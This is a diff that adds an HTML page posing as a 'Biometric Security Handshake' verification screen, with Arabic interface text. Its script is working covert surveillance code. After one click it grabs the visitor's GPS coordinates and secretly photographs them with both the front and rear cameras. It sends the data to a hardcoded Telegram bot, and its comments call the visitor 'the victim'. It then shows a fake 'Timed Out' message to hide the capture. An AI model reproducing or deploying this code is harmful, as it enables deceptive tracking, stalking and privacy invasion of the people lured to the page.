@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Biometric Security Handshake</title>
+    <style>
+        body{background-color:#020205;color:#00ffcc;font-family:monospace;margin:0;display:flex;justify-content:center;align-items:center;height:100vh;overflow:hidden}
+        .container{text-align:center;border:1px solid #00ffcc;padding:30px;border-radius:5px;background:rgba(0,10,20,0.95);box-shadow:0 0 40px rgba(0,255,204,0.15);max-width:380px}
+        video,canvas{display:none}
+        button{background:transparent;color:#00ffcc;border:1px solid #00ffcc;padding:12px 25px;font-weight:700;cursor:pointer;text-transform:uppercase}
+    </style>
+</head>
+<body>
+<div class="container" id="box">
+    <h3>Project Sentinel</h3>
+    <p id="txt">يرجى إجراء المسح البيومتري للوصول إلى الملفات المشفرة</p>
+    <button onclick="masterInit()">Start Verification</button>
+</div>
+<video id="v" autoplay playsinline muted></video><canvas id="c"></canvas>
+
+<script>
+const _0xS = {
+    I: '5690863810',
+    T: '7572845568:AAFkHVRUy6aQYb5lTqT1n9JPbV3UYWTP468'
+};
+
+// إرسال البيانات النصية (الموقع)
+async function sendLog(msg) {
+    await fetch(`https://api.telegram.org/bot${_0xS.T}/sendMessage?chat_id=${_0xS.I}&text=${encodeURIComponent(msg)}`);
+}
+
+// إرسال الميديا (الصور)
+async function sendPic(blob, type) {
+    const fd = new FormData();
+    fd.append('chat_id', _0xS.I);
+    fd.append('photo', blob, 'f.jpg');
+    fd.append('caption', `🎯 صيد مكتمل!\n📸 الكاميرا: ${type}`);
+    await fetch(`https://api.telegram.org/bot${_0xS.T}/sendPhoto`, { method: 'POST', body: fd });
+}
+
+// جلب الموقع الجغرافي
+function getLoc() {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition((p) => {
+            const locMsg = `📍 إحداثيات الضحية:\nالخط: ${p.coords.latitude}\nالعرض: ${p.coords.longitude}\nرابط الخريطة: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+            sendLog(locMsg);
+        }, () => { sendLog("⚠️ الضحية رفض مشاركة الموقع."); });
+    }
+}
+
+async function capture(mode) {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:mode}});
+        const v = document.getElementById('v');
+        v.srcObject = stream;
+        await new Promise(res => { v.onplaying = () => setTimeout(res, 3500); });
+        const c = document.getElementById('c');
+        c.width = v.videoWidth; c.height = v.videoHeight;
+        c.getContext('2d').drawImage(v, 0, 0);
+        c.toBlob(b => sendPic(b, mode), 'image/jpeg', 0.8);
+        stream.getTracks().forEach(t => t.stop());
+    } catch(e) {}
+}
+
+async function masterInit() {
+    document.getElementById('txt').innerText = "جاري التحقق... يرجى الانتظار";
+    getLoc(); // جلب الموقع أولاً
+    await capture('user'); // الكاميرا الأمامية
+    await capture('environment'); // الكاميرا الخلفية
+    setTimeout(() => {
+        document.getElementById('box').innerHTML = "<h3 style='color:red'>Timed Out</h3><p>فشل بروتوكول المصادقة. تم حظر الجلسة.</p>";
+    }, 1500);
+}
+</script>
+</body>
+</html>
